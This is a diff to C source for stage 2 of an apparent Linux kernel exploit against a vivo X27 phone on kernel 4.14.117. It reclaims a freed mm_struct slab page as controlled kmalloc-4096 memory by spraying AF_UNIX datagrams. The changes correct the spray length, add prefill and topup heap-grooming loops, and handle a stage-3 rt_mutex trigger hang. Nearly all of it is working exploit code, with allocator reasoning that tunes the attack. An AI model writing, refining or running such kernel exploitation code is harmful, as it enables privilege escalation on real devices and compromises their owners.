@@ -1,6 +1,6 @@
 /* x27_reclaim.c — vivo X27 (4.14.117) stage 2:
  *   mm_struct slab page (leaked by KernelSnitch) -> controlled kmalloc-4096
- *   page S via 3776-byte AF_UNIX SOCK_DGRAM skb payloads.
+ *   page S via 3712-byte AF_UNIX SOCK_DGRAM skb payloads.
  *
  * Why this shape (static evidence on this vmlinux):
  *   - mm_cachep: "mm_struct", 0x370, SLAB_HWCACHE_ALIGN -> stride 0x380,
@@ -16,10 +16,11 @@
  *     just-freed order-3 blocks sit at the head and are the first handed
  *     out to the next order-3 allocations.
  *   - kmalloc-4096 is order-3 with 8 objects per slab (size 4096,
- *     min_objects capped by slub_max_order=3).  A 3776-byte dgram payload +
- *     0x140 skb_shared_info == exactly one 4096-byte object, so each dgram
- *     fills one page of a fresh order-3 slab with our bytes at offsets
- *     [0, 0xEC0).
+ *     min_objects capped by slub_max_order=3).  X27's skb_shared_info is
+ *     0x180 bytes (__alloc_skb: sub w25,w21,#0x180; the HLK 0x140 figure
+ *     would push 3776 to SKB_DATA_ALIGN(0x1040)=0x1080 -> kmalloc-8192!).
+ *     So the payload length must be 3712: SKB_DATA_ALIGN(3712+0x180)=4096
+ *     == exactly one kmalloc-4096 object, our bytes at [0, 0xE80).
  *
  * The payload written here is only a placeholder (zero page + magic at
  * 0x300); the real fake-lock / fake-waiter layout comes in stage 3.
@@ -40,7 +41,7 @@
 #include <sys/socket.h>
 #include <sys/un.h>
 
-#define SPRAY_LEN       3776
+#define SPRAY_LEN       3712
 #define RC_MAGIC_OFF    0x300
 #define RC_MAGIC_VAL    0x5332583237583337ull /* "S2X27X3" */
 #define RC_IDX_OFF      0x3F8  /* per-dgram send index (unused by stage3 layout) */
@@ -60,6 +61,9 @@ static int g_do_peek = 0;
 static int g_drain_recheck = 0;
 static int g_marker = 0;
 static int g_hold = 0;
+static int g_leak_cpu_set = 0;
+static int g_prefill = 1024;   /* pre-wave1 dgrams to drain kmalloc-4096 */
+static int g_topup = 64;       /* post-wave1 dgrams to re-drain before wave2 */
 static uint64_t g_t0;
 
 /* ---- cheap mm-page oracle (helper process) ----------------------------
@@ -646,12 +650,23 @@ static int stage3_marker(uint64_t S) {
         free(buf);
         return 4;
     }
-    for (int i = 0; i < 4000 && !__atomic_load_n(&g_s3_trig_done, __ATOMIC_ACQUIRE); i++)
+    for (int i = 0; i < 1000 && !__atomic_load_n(&g_s3_trig_done, __ATOMIC_ACQUIRE); i++)
         usleep(1000);
     printf("[s3] trigger done=%d ret=%d errno=%d t=%llums\n",
            __atomic_load_n(&g_s3_trig_done, __ATOMIC_ACQUIRE), g_s3_trig_ret,
            g_s3_trig_errno, (unsigned long long)(now_ms() - g_t0));
     fflush(stdout);
+    if (!__atomic_load_n(&g_s3_trig_done, __ATOMIC_ACQUIRE)) {
+        /* G is stuck inside rt_mutex_adjust_prio_chain: the trylock on
+         * S+0x500 kept failing, i.e. page S is NOT our dgram page (stale
+         * lock->wait_lock != 0).  The chain retries with T's pi_lock
+         * released; killing T (exit_group kills every thread) clears
+         * T->pi_blocked_on and lets G fall out of the retry loop. */
+        printf("[s3] TRIGGER HANG (S not ours?); exit_group to release G\n");
+        fflush(stdout);
+        usleep(20000);
+        _exit(5);
+    }
     usleep(30000);
     int found = 0;
     /* The fake lock sits at S+0x500 = page 0 of the reclaimed order-3 slab;
@@ -837,7 +852,7 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--scan") && i + 1 < argc) g_scan = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--repeats") && i + 1 < argc) g_repeats = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--brute-threads") && i + 1 < argc) g_brute_threads = atoi(argv[++i]);
-        else if (!strcmp(argv[i], "--leak-cpu") && i + 1 < argc) g_cpu = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--leak-cpu") && i + 1 < argc) { g_cpu = atoi(argv[++i]); g_leak_cpu_set = 1; }
         else if (!strcmp(argv[i], "--parent-cpu") && i + 1 < argc) g_parent_cpu = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--max-dgrams") && i + 1 < argc) g_max_dgrams = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--probe-warm") && i + 1 < argc) g_probe_warm = atoi(argv[++i]);
@@ -854,14 +869,18 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--peek")) g_do_peek = 1;
         else if (!strcmp(argv[i], "--drain-recheck")) g_drain_recheck = 1;
         else if (!strcmp(argv[i], "--marker")) g_marker = 1;
+        else if (!strcmp(argv[i], "--prefill") && i + 1 < argc) g_prefill = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--topup") && i + 1 < argc) g_topup = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--hold")) g_hold = 1;
         else {
             printf("usage: %s [--pre-slabs N] [--post-slabs N] [--burst-socks N]"
                    " [--spray-socks N] [--probe] [--no-spray] [--threads N]"
-                   " [--scan N] [--repeats N] [--leak-cpu N] [--parent-cpu N]\n", argv[0]);
+                   " [--scan N] [--repeats N] [--leak-cpu N] [--parent-cpu N]"
+                   " [--prefill N] [--topup N] [--marker] [--hold]\n", argv[0]);
             return 2;
         }
     }
+    if (!g_leak_cpu_set) g_cpu = g_parent_cpu;
     if (g_burst_socks < 0 || g_burst_socks > RC_MAX_SOCKS) g_burst_socks = 256;
     if (g_spray_socks < 0 || g_spray_socks > RC_MAX_SOCKS) g_spray_socks = 64;
     if (g_pre_slabs < 1) g_pre_slabs = 16;
@@ -1016,6 +1035,29 @@ int main(int argc, char **argv) {
            g_burst_socks, g_spray_socks, (unsigned long long)(now_ms() - t0));
     fflush(stdout);
 
+    /* ---- 5b. prefill kmalloc-4096 (the skb-data cache) -----------------
+     * Dgram data objects are kmalloc-4096 (3712 + 0x180 skb_shared_info).
+     * Sending dgrams BEFORE S is freed drains every free object sitting in
+     * kmalloc-4096's per-CPU slab and node partial list, so the first dgram
+     * sent after wave2 must allocate a fresh order-3 slab -- which is S
+     * (buddy LIFO head).  A short topup after wave1 re-drains whatever the
+     * wave1 churn handed back.  Each post-wave2 dgram goes to its own burst
+     * socket (1 dgram per socket) so MSG_PEEK on the queue head sees it. */
+    int pre1 = 0, pre2 = 0;
+    if (g_do_spray && g_prefill > 0) {
+        for (int i = 0; i < g_spray_socks && pre1 < g_prefill; i++) {
+            for (int k = 0; k < 4096 && pre1 < g_prefill; k++) {
+                *(uint32_t *)(payload + RC_IDX_OFF) = (uint32_t)pre1;
+                if (send(g_sv[i][0], payload, SPRAY_LEN, MSG_DONTWAIT) != (ssize_t)SPRAY_LEN)
+                    break;
+                pre1++;
+            }
+        }
+        printf("[rc] prefill#1 sent=%d t=%llums\n", pre1,
+               (unsigned long long)(now_ms() - t0));
+        fflush(stdout);
+    }
+
     /* ---- 6. free sleeper mm_structs in two waves -----------------------
      * Wave 1 (pre children, fork order): each full slab freezes onto the CPU3
      * cpu_partial list; once pobjects > 13 the list is drained and S's slab
@@ -1031,34 +1073,39 @@ int main(int argc, char **argv) {
            (unsigned long long)(now_ms() - t0),
            (unsigned long long)(now_ms() - tfree));
     fflush(stdout);
+    if (g_do_spray && g_topup > 0) {
+        for (int i = 0; i < g_spray_socks && pre2 < g_topup; i++) {
+            for (int k = 0; k < 4096 && pre2 < g_topup; k++) {
+                *(uint32_t *)(payload + RC_IDX_OFF) = (uint32_t)(pre1 + pre2);
+                if (send(g_sv[i][0], payload, SPRAY_LEN, MSG_DONTWAIT) != (ssize_t)SPRAY_LEN)
+                    break;
+                pre2++;
+            }
+        }
+        printf("[rc] prefill#2 sent=%d t=%llums\n", pre2,
+               (unsigned long long)(now_ms() - t0));
+        fflush(stdout);
+    }
+    uint64_t tw2 = now_ms();
     kill_reap_seq(pids + pre_n_actual, npids - pre_n_actual);
     printf("[rc] wave2 (post) reaped %d t=%llums (kill+reap %llums)\n",
            npids - pre_n_actual, (unsigned long long)(now_ms() - t0),
-           (unsigned long long)(now_ms() - tfree));
+           (unsigned long long)(now_ms() - tw2));
     fflush(stdout);
 
-    /* ---- 7. spray 3776B dgrams -> kmalloc-4096 order-3 slabs ---------- */
+    /* ---- 7. burst dgrams right after the free -> claim S in a fresh slab */
     if (g_do_spray) {
         uint64_t ts = now_ms();
         if (g_max_dgrams < 1) g_max_dgrams = 1;
         for (int i = 0; i < g_burst_socks && g_burst_sent < g_max_dgrams; i++) {
-            *(uint32_t *)(payload + RC_IDX_OFF) = (uint32_t)g_burst_sent;
+            *(uint32_t *)(payload + RC_IDX_OFF) = (uint32_t)(pre1 + pre2 + g_burst_sent);
             if (send(g_bv[i][0], payload, SPRAY_LEN, MSG_DONTWAIT) == (ssize_t)SPRAY_LEN)
                 g_burst_sent++;
         }
-        for (int i = 0; i < g_spray_socks && g_burst_sent + g_spray_sent < g_max_dgrams; i++) {
-            for (int k = 0; k < 4096 && g_burst_sent + g_spray_sent < g_max_dgrams; k++) {
-                *(uint32_t *)(payload + RC_IDX_OFF) = (uint32_t)(g_burst_sent + g_spray_sent);
-                if (send(g_sv[i][0], payload, SPRAY_LEN, MSG_DONTWAIT) != (ssize_t)SPRAY_LEN)
-                    break;
-                g_spray_sent++;
-            }
-        }
-        printf("[rc] spray sent burst=%d spray=%d total=%d (%d order-3 slabs) in %llums t=%llums\n",
-               g_burst_sent, g_spray_sent, g_burst_sent + g_spray_sent,
-               (g_burst_sent + g_spray_sent) / 8,
-               (unsigned long long)(now_ms() - ts),
-               (unsigned long long)(now_ms() - t0));
+        printf("[rc] burst sent=%d (prefill %d+%d) total=%d t=%llums in %llums\n",
+               g_burst_sent, pre1, pre2, pre1 + pre2 + g_burst_sent,
+               (unsigned long long)(now_ms() - t0),
+               (unsigned long long)(now_ms() - ts));
         fflush(stdout);
         if (g_do_peek) peek_scan(S);
     }
